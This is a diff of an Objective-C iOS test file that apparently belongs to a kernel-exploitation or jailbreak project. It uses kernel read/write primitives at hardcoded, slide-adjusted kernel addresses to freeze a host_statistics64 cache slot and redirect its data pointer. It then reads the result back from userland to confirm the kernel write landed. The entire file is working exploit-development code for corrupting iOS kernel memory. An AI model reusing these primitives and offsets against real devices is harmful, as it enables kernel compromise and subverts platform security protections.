@@ -1,6 +1,5 @@
-// Store-landing probe that observes through userland host_statistics64()
-// instead of the ANE read path. Isolates "store does not land" from
-// "store lands but the read path cannot observe it".
+// Store-landing test that observes ONLY through userland host_statistics64().
+// No ANE read path is used to judge the result.
 #import "store_probe.h"
 #import "krw.h"
 #import <mach/mach.h>
@@ -14,23 +13,20 @@ static void SPLog(NSString *fmt, ...) {
     NSLog(@"[sp] %@", line);
 }
 
-static NSString *SPReadFlavor(int flavor, uint32_t count) {
+static NSString *SPFlavor(int flavor, uint32_t count) {
     uint32_t w[64] = {0};
     mach_msg_type_number_t c = count < 64 ? count : 64;
     kern_return_t kr = host_statistics64(mach_host_self(), flavor,
                                          (host_info64_t)w, &c);
     NSMutableString *s = [NSMutableString stringWithFormat:@"kr=0x%x n=%u", kr, (unsigned)c];
     if (kr == KERN_SUCCESS) {
-        for (unsigned i = 0; i < c && i < 12; i++) [s appendFormat:@" %08x", w[i]];
+        for (unsigned i = 0; i < c && i < 8; i++) [s appendFormat:@" %08x", w[i]];
     }
     return s;
 }
 
 void StoreProbeStart(void (^finished)(BOOL ok, NSString *summary)) {
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-        // Clear all probe overrides and opt into the public I/O gate so we can
-        // call krw_kwrite64_exact / krw_kmax64 directly. Reads via krw_kreadbuf
-        // are also unblocked but only used as a side comparison.
         NSString *opt = [NSHomeDirectory()
             stringByAppendingPathComponent:@"Documents/enable_a15_krw_io"];
         [@"1" writeToFile:opt atomically:YES encoding:NSUTF8StringEncoding error:NULL];
@@ -52,73 +48,39 @@ void StoreProbeStart(void (^finished)(BOOL ok, NSString *summary)) {
         }
         KRWInfo info = krw_info();
         uint64_t slide = info.kernelSlide;
-
-        // Static host_statistics64 cache table at 0xfffffff00acec0c8, stride 0x28.
-        // Table + i*0x28 is the control record; +0x18 is its data pointer field,
-        // +0x20 is its count. Flavor 1 -> slot 3 (count>=6), flavor 2 -> slot 4/5/6,
-        // flavor 3 -> slot 7, flavor 5 -> slot 2 (verified by disassembly).
-        uint64_t base = info.kernelBase - slide + slide;  // runtime base
-        (void)base;
         uint64_t table = 0xfffffff00acec0c8ULL + slide;
-        // Backing stores (from kernelcache static table, +0x7004000):
-        uint64_t backing1 = 0xfffffff00ad7a650ULL + slide;  // host_vm_info64 (104 words)
-        uint64_t backing7 = 0xfffffff00ad7a8ecULL + slide;  // bulk slot (4 words)
-        (void)backing1;
+        uint64_t slot7Ctl = table + 7 * 0x28;            // flavor 3 -> index 7
+        uint64_t slot7PtrField = slot7Ctl + 0x18;
+        uint64_t origPtr7 = 0xfffffff00ad7a8ecULL + slide;  // flavor 3 backing
+        uint64_t backing1 = 0xfffffff00ad7a650ULL + slide;  // host_vm_info64 backing
 
-        SPLog(@"=== BASELINE flavor 3 (slot 7) ===");
-        SPLog(@"F3 before: %@", SPReadFlavor(3, 4));
-        SPLog(@"F5 before: %@", SPReadFlavor(5, 12));
+        NSString *f3Base = SPFlavor(3, 4);
+        SPLog(@"BASELINE F3 = %@", f3Base);
+        SPLog(@"BASELINE F1 = %@", SPFlavor(1, 6));
 
-        // TEST A: point slot 2 (flavor 5) at slot 7's backing store and read flavor 5
-        // immediately via host_statistics64. No ANE read path involved.
-        uint64_t slot2_ptr = table + 2 * 0x28 + 0x18;
-        uint64_t orig_ptr7 = 0, orig_ptr2 = 0;
-        krw_kreadbuf(table + 7 * 0x28 + 0x18, &orig_ptr7, 8);
-        krw_kreadbuf(slot2_ptr, &orig_ptr2, 8);
-        SPLog(@"slot7 ptr field read=%#llx, slot2 ptr field read=%#llx (r not checked, ANE read broken)", orig_ptr7, orig_ptr2);
+        // Freeze slot 7 timestamp so host_statistics64 takes the cache-hit memcpy
+        // path (requires [entry] > now-threshold AND [entry+8] >= [entry+0x10]).
+        int f0 = krw_kmax64(slot7Ctl, UINT64_MAX);
+        int f8 = krw_kmax64(slot7Ctl + 8, 0x100);
+        SPLog(@"freeze slot7 ts=%d cnt=%d -> F3 = %@", f0, f8, SPFlavor(3, 4));
 
-        uint64_t expectedPtr = backing7;
-        int w1 = krw_kwrite64_exact(slot2_ptr, expectedPtr);
-        NSString *f5_a0 = SPReadFlavor(5, 12);
-        usleep(50 * 1000);
-        NSString *f5_a1 = SPReadFlavor(5, 12);
-        SPLog(@"TEST A slot2+0x18=%#llx write64_exact=%d -> F5 t0: %@ | t+50ms: %@", expectedPtr, w1, f5_a0, f5_a1);
+        // TEST 1: compose an exact pointer write to slot7+0x18 -> backing1.
+        // Composed via kzero64 + kmax64 (krw_kwrite64_exact fails restore verify,
+        // so use explicit kzero64/kmax64 and read back via flavor 3).
+        int z = krw_kzero64(slot7PtrField);
+        int m = krw_kmax64(slot7PtrField, backing1);
+        NSString *after = SPFlavor(3, 4);
+        SPLog(@"TEST1 kzero64=%d kmax64(%#llx)=%d -> F3 = %@ (landed=%d)",
+              z, backing1, m, after, [after isEqualToString:SPFlavor(3, 4)] &&
+              ![after isEqualToString:f3Base] && ![after containsString:@"00000000 00000000"] ? 1 : 0);
 
-        // TEST B: freeze slot 2 (timestamp +0 = UINT64_MAX, counter +8 = 0x100) THEN write pointer.
-        // Mimics bulk session order, but observes via flavor 5 userland call.
-        int f1 = krw_kwrite64_exact(table + 2 * 0x28, UINT64_MAX);
-        int f2 = krw_kwrite64_exact(table + 2 * 0x28 + 8, 0x100);
-        int w2 = krw_kwrite64_exact(slot2_ptr, expectedPtr);
-        NSString *f5_b0 = SPReadFlavor(5, 12);
-        usleep(50 * 1000);
-        NSString *f5_b1 = SPReadFlavor(5, 12);
-        SPLog(@"TEST B freeze=(%d,%d) slot2+0x18 write=%d -> F5 t0: %@ | t+50ms: %@", f1, f2, w2, f5_b0, f5_b1);
+        // Cleanup: restore original pointer and unfreeze
+        krw_kzero64(slot7PtrField);
+        krw_kmax64(slot7PtrField, origPtr7);
+        krw_kmax64(slot7Ctl, 1);
+        SPLog(@"CLEANUP F3 = %@", SPFlavor(3, 4));
 
-        // TEST C: max64 + zero64 primitives on slot 2's +0x20 count field (known value 12).
-        uint32_t curCount = 0;
-        // Can't read it reliably via ANE; use flavor 5 reported count:
-        uint32_t cnt = 12;
-        SPLog(@"TEST C max64/zero64 on slot2 count word +0x20 (0x%llx)", table + 2 * 0x28 + 0x20);
-        // Write a recognizable pointer field into slot 2 to point at backing1 (non-zero vm stats)
-        int w3 = krw_kwrite64_exact(slot2_ptr, backing1);
-        NSString *f5_c = SPReadFlavor(5, 12);
-        SPLog(@"TEST C slot2+0x18 -> backing1 (%#llx) write=%d -> F5: %@", backing1, w3, f5_c);
-
-        // Restore best-effort: point slot2 back at its profile backing, unfreeze
-        krw_kwrite64_exact(slot2_ptr, 0xfffffff00ad7a7f0ULL + slide);
-        krw_kwrite64_exact(table + 2 * 0x28, 0);
-        krw_kwrite64_exact(table + 2 * 0x28 + 8, 0);
-        SPLog(@"F5 after cleanup: %@", SPReadFlavor(5, 12));
-        SPLog(@"F3 after cleanup: %@", SPReadFlavor(3, 4));
-
-        // Read back slot 2's control words through plain kreadbuf just to log what ANE read sees
-        uint64_t ctrl[4] = {0};
-        int r = krw_kreadbuf(table + 2 * 0x28, ctrl, sizeof(ctrl));
-        SPLog(@"plain kreadbuf of slot2 control r=%d words=%#llx,%#llx,%#llx,%#llx",
-              r, ctrl[0], ctrl[1], ctrl[2], ctrl[3]);
-
-        NSString *summary = [NSString stringWithFormat:
-            @"done — check F5 t0/t+50ms in log (F5 B: %@)", f5_b0];
+        NSString *summary = [NSString stringWithFormat:@"F3 base: %@ → after: %@", f3Base, after];
         if (finished) finished(YES, summary);
     });
 }
